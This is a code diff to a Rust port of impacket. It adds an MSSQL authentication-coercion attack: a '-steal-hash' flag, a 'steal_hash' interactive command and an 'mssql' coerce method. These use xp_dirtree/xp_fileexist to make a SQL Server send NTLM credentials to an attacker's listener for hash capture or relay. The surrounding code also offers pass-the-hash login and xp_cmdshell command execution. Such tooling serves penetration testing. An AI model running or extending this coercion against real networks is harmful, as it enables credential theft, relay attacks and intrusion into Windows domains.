@@ -878,6 +878,7 @@ fn cmd_mssqlclient(args: &[String]) {
         println!("  -sql-auth           Force SQL Server native authentication");
         println!("  -hashes LM:NT       NTLM hash for Windows pass-the-hash authentication");
         println!("  -command \"<QUERY>\"  Execute SQL batch query and exit");
+        println!("  -steal-hash <IP>    Force outbound NTLM auth to listener via xp_dirtree/xp_fileexist");
         println!();
         println!("Interactive Commands (when -command is omitted):");
         println!("  <SQL QUERY>         Execute SQL query / batch (e.g. SELECT @@VERSION)");
@@ -885,6 +886,7 @@ fn cmd_mssqlclient(args: &[String]) {
         println!("  enable_xp_cmdshell  Enable xp_cmdshell via sp_configure");
         println!("  disable_xp_cmdshell Disable xp_cmdshell via sp_configure");
         println!("  xp_cmdshell <cmd>   Execute operating system command via xp_cmdshell");
+        println!("  steal_hash <IP>     Trigger outbound NTLM coercion via xp_dirtree to listener");
         println!("  help, ?             Show command help");
         println!("  exit, quit, q       Disconnect and exit");
         return;
@@ -903,6 +905,7 @@ fn cmd_mssqlclient(args: &[String]) {
     let mut force_windows_auth = false;
     let mut force_sql_auth = false;
     let mut single_command: Option<String> = None;
+    let mut steal_hash_target: Option<String> = None;
 
     let mut i = 1;
     while i < args.len() {
@@ -923,6 +926,10 @@ fn cmd_mssqlclient(args: &[String]) {
             }
             "-command" | "-c" if i + 1 < args.len() => {
                 single_command = Some(args[i + 1].clone());
+                i += 1;
+            }
+            "-steal-hash" | "-steal-unc" | "-coerce" if i + 1 < args.len() => {
+                steal_hash_target = Some(args[i + 1].clone());
                 i += 1;
             }
             _ => {}
@@ -994,6 +1001,21 @@ fn cmd_mssqlclient(args: &[String]) {
         println!("[+] Logged in successfully: {}", ver);
     } else {
         println!("[+] Logged in successfully (Database: {})", client.database);
+    }
+
+    if let Some(ref target) = steal_hash_target {
+        println!("[*] Forcing outbound NTLM authentication to '{}' via master..xp_dirtree...", target);
+        match client.coerce_unc_auth(target) {
+            Ok(()) => {
+                println!("[+] Outbound coercion triggered successfully!");
+                println!("[*] Check listener ({}) for NetNTLMv2 hash or relayed session.", target);
+            }
+            Err(e) => {
+                eprintln!("[-] Coercion failed: {}", e);
+                std::process::exit(1);
+            }
+        }
+        return;
     }
 
     if let Some(ref cmd) = single_command {
@@ -1072,6 +1094,15 @@ fn cmd_mssqlclient(args: &[String]) {
                     }
                 }
                 Err(e) => eprintln!("[-] xp_cmdshell error: {}", e),
+            }
+            continue;
+        }
+        if let Some(target) = trimmed.strip_prefix("steal_hash ").or_else(|| trimmed.strip_prefix("steal_unc ")) {
+            let target = target.trim();
+            println!("[*] Forcing outbound NTLM authentication to '{}' via master..xp_dirtree...", target);
+            match client.coerce_unc_auth(target) {
+                Ok(()) => println!("[+] Outbound coercion triggered! Check listener for NetNTLM hash or relay."),
+                Err(e) => eprintln!("[-] Coercion error: {}", e),
             }
             continue;
         }
@@ -4931,15 +4962,16 @@ fn cmd_coerce(args: &[String]) {
     if args.is_empty() {
         println!("Usage: impacket-rs coerce <TARGET> -listener <LISTENER_IP/HOST> [options]");
         println!();
-        println!("Coerce remote Windows authentication over Active Directory MSRPC protocols:");
+        println!("Coerce remote Windows authentication over Active Directory MSRPC & Database protocols:");
         println!("  [MS-EFSR]  Encrypting File System (EfsRpcOpenFileRaw - PetitPotam)");
         println!("  [MS-RPRN]  Print System Remote Protocol (RpcRemoteFindFirstPrinterChangeNotificationEx - PrinterBug)");
         println!("  [MS-FSRVP] File Server Remote VSS Protocol (IsPathSupported - ShadowCoerce)");
         println!("  [MS-DFSNM] DFS Namespace Management (NetrDfsRemoveStdRoot - DFSCoerce)");
+        println!("  [MS-TDS]   Microsoft SQL Server (master..xp_dirtree / xp_fileexist - MSSQL Coerce)");
         println!();
         println!("Options:");
         println!("  -listener <HOST>      Target listener IP or hostname to coerce authentication to (required)");
-        println!("  -method <METHOD>      Coercion protocol: all, efsr, rprn, fsrvp, dfsnm (default: all)");
+        println!("  -method <METHOD>      Coercion protocol: all, efsr, rprn, fsrvp, dfsnm, mssql (default: all)");
         println!("  -share <SHARE>        Share name for DFS / FSRVP (default: test)");
         println!("  -pipe <PIPE>          Named pipe override for EFSR (default: efsrpc, fallback to lsarpc, samr)");
         println!();
@@ -5002,6 +5034,7 @@ fn cmd_coerce(args: &[String]) {
     let run_rprn = method == "all" || method == "rprn";
     let run_fsrvp = method == "all" || method == "fsrvp";
     let run_dfsnm = method == "all" || method == "dfsnm";
+    let run_mssql = method == "all" || method == "mssql";
 
     // 1. [MS-RPRN] Print System Remote Protocol
     if run_rprn {
@@ -5120,6 +5153,53 @@ fn cmd_coerce(args: &[String]) {
             }
             Err(e) => {
                 println!("[-] [MS-DFSNM] Failed to connect to \\PIPE\\netdfs: {}", e);
+            }
+        }
+    }
+
+    // 5. [MS-TDS] Microsoft SQL Server Coercion
+    if run_mssql {
+        println!("[*] Testing [MS-TDS] SQL Server Coercion via master..xp_dirtree / xp_fileexist...");
+        let port = spec.target_port.unwrap_or(1433);
+        let host = spec.effective_target_ip();
+        let addr = format!("{}:{}", host, port);
+        match impacket_mssql::MssqlClient::connect(&addr) {
+            Ok(mut client) => {
+                let password_str = spec
+                    .password
+                    .as_ref()
+                    .map(|p| p.expose_secret())
+                    .unwrap_or("");
+                let logged_in = if !spec.domain.is_empty() || spec.hashes.is_some() || spec.username.contains('\\') {
+                    let domain = if spec.domain.is_empty() {
+                        spec.username.split_once('\\').map(|(d, _)| d).unwrap_or("")
+                    } else {
+                        &spec.domain
+                    };
+                    let user = spec.username.split('\\').next_back().unwrap_or(&spec.username);
+                    client.login_windows(domain, user, password_str, spec.hashes.as_ref(), "master").is_ok()
+                } else if !spec.username.is_empty() {
+                    client.login_sql(&spec.username, password_str, "master").is_ok()
+                } else {
+                    false
+                };
+
+                if logged_in {
+                    match client.coerce_unc_auth(&listener) {
+                        Ok(()) => {
+                            println!("[+] [MS-TDS] UNC coercion executed via xp_dirtree/xp_fileexist");
+                            println!("[*] Check listener {} for MSSQL service/machine account authentication", listener);
+                        }
+                        Err(e) => {
+                            println!("[-] [MS-TDS] UNC coercion failed: {}", e);
+                        }
+                    }
+                } else {
+                    println!("[-] [MS-TDS] MSSQL authentication failed. Coercion requires valid SQL login.");
+                }
+            }
+            Err(e) => {
+                println!("[-] [MS-TDS] Failed to connect to MSSQL on {}: {}", addr, e);
             }
         }
     }
